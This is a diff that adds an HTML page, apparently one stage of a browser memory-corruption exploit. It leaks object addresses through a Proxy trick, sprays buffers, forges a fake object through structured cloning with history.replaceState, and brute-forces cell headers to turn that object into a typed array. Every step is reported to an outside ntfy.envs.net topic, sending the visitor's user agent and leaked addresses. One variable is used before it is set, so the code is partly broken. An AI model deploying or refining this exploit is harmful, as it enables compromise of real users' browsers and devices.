@@ -1,0 +1,180 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>w4</title>
+<style>
+  html,body{margin:0;background:#000;color:#c0ffc0;font:12px/1.45 monospace;padding:8px}
+  #big{font:15px/1.4 monospace;font-weight:700;white-space:pre-wrap;word-break:break-all}
+  #log{color:#9a85b8;font-size:10px;white-space:pre-wrap;margin-top:8px}
+</style>
+</head>
+<body>
+<div id="big">w4 starting…</div>
+<div id="log"></div>
+<script>
+// 2026-12-13: fakeobj is confirmed on 14.04 (WOB2 identityIsProbe=true).
+// This page turns it into a typed array.
+//
+// Key point vs the hung attempt: the fake cell lives in fakeHost's inline
+// slots, so the header can be rewritten in place AFTER one clone. Re-cloning
+// per candidate copied the two 4 MiB buffers every time and wedged the browser.
+(function () {
+  "use strict";
+  var big = document.getElementById("big");
+  var logEl = document.getElementById("log");
+  var TOPIC = "rmiharg-949beb0e10cc4fa0b3";
+  var seq = 0, sent = 0;
+  function send(line) {
+    seq++; sent++;
+    var t = "W4 " + seq + " " + line;
+    try { var img = new Image(); img.src = "https://ntfy.envs.net/" + TOPIC + "/publish?message=" + encodeURIComponent(t); } catch (e) {}
+    try { console.log("[W4] " + t); } catch (e) {}
+    logEl.textContent += t + "\n";
+  }
+  function show(t) { big.textContent = t; }
+
+  var f64 = new Float64Array(1), u32 = new Uint32Array(f64.buffer);
+  function hx(a) { return (a.hi >>> 0).toString(16).padStart(8, "0") + (a.lo >>> 0).toString(16).padStart(8, "0"); }
+
+  var hdr = new Float64Array(1), hb = new Uint8Array(hdr.buffer);
+  function header(sid, indexing, type, flags, state) {
+    hb[0] = sid & 0xff; hb[1] = (sid >>> 8) & 0xff; hb[2] = 0; hb[3] = 0;
+    hb[4] = indexing & 0xff; hb[5] = type & 0xff; hb[6] = flags & 0xff; hb[7] = state & 0xff;
+    return hdr[0];
+  }
+
+  function leakAddrof(objs) {
+    class Leaker { leak() { return super.foo; } }
+    Leaker.prototype.__proto__ = new Proxy({}, { get: function (t, p, r) { return r; } });
+    var leakFn = Leaker.prototype.leak;
+    var scope = (function () { return leakFn(); })();
+    var getter = function () {};
+    for (var i = 0; i < 0x4000; i++) getter[i] = i;
+    for (var j = 0; j < objs.length; j++) getter[j] = objs[j];
+    Object.defineProperty(scope, "a", { get: getter, configurable: true });
+    var sym = Object(scope.a);
+    var s = sym.toString().slice(7);
+    var view = new DataView(new ArrayBuffer(8));
+    var out = [];
+    for (var k = 0; k < objs.length; k++) {
+      for (var q = 0; q < 4; q++) {
+        var c = s.charCodeAt(k * 4 + q);
+        view.setUint8(q * 2, c & 0xff);
+        view.setUint8(q * 2 + 1, c >> 8);
+      }
+      out.push({ lo: view.getUint32(0, true), hi: view.getUint32(4, true) });
+    }
+    return out;
+  }
+
+  send("START ua=" + navigator.userAgent.slice(0, 60) + " buf=0x" + BUF.toString(16));
+  show("w2 building…");
+
+  var CLEN = 0x10000;   // 0x400 does not fire; 0x10000 gives len 0x50001
+  var qs = new URLSearchParams(location.search);
+  var BUF = parseInt(qs.get("b"), 0) || 0x200000;   // ?b=0x40000 for a lighter run
+  var crafted = new Array(CLEN);
+  var spray = new Array(crafted.length - 3);
+  var i = 0;
+  spray[i++] = BigInt(1);
+  spray[i++] = new ArrayBuffer(BUF);
+  spray[i++] = new ArrayBuffer(BUF);
+  for (; i < spray.length; i++) spray[i] = {};
+  crafted[0] = spray;
+  crafted[1] = {};
+  crafted[2] = crafted;
+  crafted[crafted.length - 6] = -64000;
+
+  // header for the fake cell; q2 is the vector, q3 the length
+  var fakeHost = { q0: header(0x80, 0, 0x2c, 6, 1), q1: 1.1, q2: 1.1, q3: { keep: 0x41414141 } };
+
+  var hostAddr = null;
+  try { hostAddr = leakAddrof([fakeHost])[0]; } catch (e) { send("ADDROF threw=" + e.name); return; }
+  var lo = (hostAddr.lo + 0x10) >>> 0;
+  var hi = hostAddr.hi + (lo < hostAddr.lo ? 1 : 0);
+  var fakeAddr = { lo: lo, hi: hi };
+  send("HOST 0x" + hx(hostAddr) + " fake=0x" + hx(fakeAddr));
+
+  var s1 = new Uint32Array(spray[1]);
+  var s2 = new Uint32Array(spray[2]);
+  for (var w = 0; w < s1.length; w += 2) { s1[w] = fakeAddr.lo; s1[w + 1] = fakeAddr.hi; }
+  s2.set(s1);
+
+  // ---- ONE clone --------------------------------------------------------
+  var st = null;
+  try {
+    history.replaceState(crafted, "");
+    st = history.state;
+    history.replaceState(null, "");
+  } catch (e) { send("CLONE threw=" + e.name + ":" + String(e.message).slice(0, 40)); show("clone threw"); return; }
+
+  try { crafted = null; spray = null; } catch (e) {}
+  var clen = st ? st.length : -1;
+  var t2 = st ? typeof st[2] : "null";
+  send("CLONE len=0x" + (clen >>> 0).toString(16) + " slot2=" + t2);
+  if (!st || t2 !== "object") { show("w3\nno fake object"); send("VERDICT no-fake-object"); return; }
+
+  var fake = st[2];
+  if (fake === st) {
+    send("SELF slot2 is the root array -- mechanism did not fire at this size");
+    show("w3\nslot2 === root, mechanism did not fire");
+    send("VERDICT self-reference");
+    return;
+  }
+  // A header sweep only means anything if this object really is our cell.
+  try {
+    var fa = leakAddrof([fake])[0];
+    var same = (fa.lo === fakeAddr.lo && fa.hi === fakeAddr.hi);
+    send("IDENTITY fake=0x" + hx(fa) + " expected=0x" + hx(fakeAddr) + " match=" + same);
+    if (!same) { show("w3\nfake object is elsewhere"); send("VERDICT not-our-cell"); return; }
+  } catch (e) { send("IDENTITY threw=" + e.name); }
+  show("w4 fake object live, sweeping headers…");
+
+  // ---- sweep on the live object ----------------------------------------
+  var types = [0x2c, 0x2b, 0x2d, 0x2a, 0x29, 0x28, 0x2e, 0x30];
+  var found = null;
+  var tries = 0;
+
+  function probe() {
+    var len = null, bpe = null;
+    try { len = fake.length; } catch (e) { return false; }
+    if (typeof len !== "number") return false;
+    try { bpe = fake.BYTES_PER_ELEMENT; } catch (e) { bpe = undefined; }
+    // a real view reports 1/2/4/8; anything else (undefined, object) is not it
+    if (!(bpe === 1 || bpe === 2 || bpe === 4 || bpe === 8)) return false;
+    return { len: len, bpe: bpe };
+  }
+
+  for (var ti = 0; ti < types.length && !found; ti++) {
+    for (var sid = 0x20; sid <= 0x3ff; sid++) {
+      fakeHost.q0 = header(sid, 0, types[ti], 6, 1);
+      tries++;
+      if ((tries % 32) === 0) { show("w4 sweeping… sid=0x" + sid.toString(16) + " type=0x" + types[ti].toString(16)); }
+      var r = null;
+      try { r = probe(); } catch (e) { r = null; }
+      if (r) {
+        found = { sid: sid, type: types[ti], len: r.len, bpe: r.bpe };
+        break;
+      }
+    }
+  }
+
+  if (!found) {
+    show("w3\nno typed-array header in " + tries + " tries");
+    send("VERDICT no-match tries=" + tries);
+    send("DONE");
+    return;
+  }
+
+  send("FOUND sid=0x" + found.sid.toString(16) + " type=0x" + found.type.toString(16) +
+    " len=" + found.len + " bpe=" + found.bpe + " tries=" + tries);
+  show("w4 FOUND\nsid=0x" + found.sid.toString(16) + " type=0x" + found.type.toString(16) +
+    "\nlen=" + found.len + " bpe=" + found.bpe);
+  send("VERDICT typed-array-found");
+  send("DONE");
+})();
+</script>
+</body>
+</html>
